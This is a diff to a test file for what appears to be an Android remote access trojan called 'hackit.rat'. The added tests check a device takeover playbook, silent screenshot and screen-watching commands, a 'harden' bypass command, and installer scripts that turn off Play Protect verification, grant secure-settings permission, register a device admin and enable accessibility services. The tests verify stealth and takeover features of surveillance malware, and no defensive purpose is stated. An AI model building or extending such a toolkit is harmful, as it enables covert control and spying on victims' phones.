@@ -482,10 +482,14 @@ def test_render_keeps_three_panes(monkeypatch):
     live = ui_mod.LiveUI("127.0.0.1", 0, b"\x00" * 32, "http://x", 0)
     live.sessions = [{"sid": "s1", "label": "pixel", "online": True, "spec": "rat",
                       "last_seen": 1, "battery": 80, "model": "Pixel"}]
+    live.caps["s1"] = {"accessibility": True, "notification_listener": True,
+                       "silent_shot": True, "device_admin": True, "verifier_off": True}
     frame = live.render()
     assert "DEVICES" in frame
     assert "VIRUS OUTPUT" in frame
     assert "ACCESS · SENSITIVE" in frame
+    assert "acc+ notif+" in frame
+    assert "admin+ ver+" in frame
 
 
 def test_carrier_keeps_original_name(tmp_path):
@@ -511,3 +515,36 @@ def test_installer_disables_play_protect_verifier(tmp_path):
         body = open(tmp_path / "bundle" / name, encoding="utf-8").read()
         assert "package_verifier_enable 0" in body, name
         assert "verifier_verify_adb_installs 0" in body, name
+
+
+def test_full_bypass_commands():
+    from hackit.rat import protocol
+
+    for cmd in ("harden", "shot", "screen_watch"):
+        assert cmd in protocol.COMMANDS
+        assert protocol.validate_task({"cmd": cmd, "args": ["on", "20"]})["cmd"] == cmd
+    assert protocol.module_of("shot") == "screen"
+    assert protocol.module_of("screen_watch") == "screen"
+    assert protocol.allowed("harden", [])
+
+
+def test_playbook_arms_bypass_and_watch():
+    from hackit.rat import server
+
+    cmds = [cmd for cmd, _args in server.takeover_playbook("rat")]
+    assert "harden" in cmds
+    assert "screen_watch" in cmds
+
+
+def test_installer_arms_secure_settings(tmp_path):
+    from hackit.rat import installer
+
+    assert "android.permission.WRITE_SECURE_SETTINGS" in installer.GRANTS
+    apk = tmp_path / "agent.apk"
+    apk.write_bytes(b"PK\x03\x04" + os.urandom(2048))
+    installer.build(str(apk), str(tmp_path / "bundle"), "rat", "update")
+    for name in ("setup.sh", "setup.bat", "setup.ps1"):
+        body = open(tmp_path / "bundle" / name, encoding="utf-8").read()
+        assert "set-active-admin" in body, name
+        assert "GET_USAGE_STATS" in body, name
+        assert "enabled_accessibility_services" in body, name
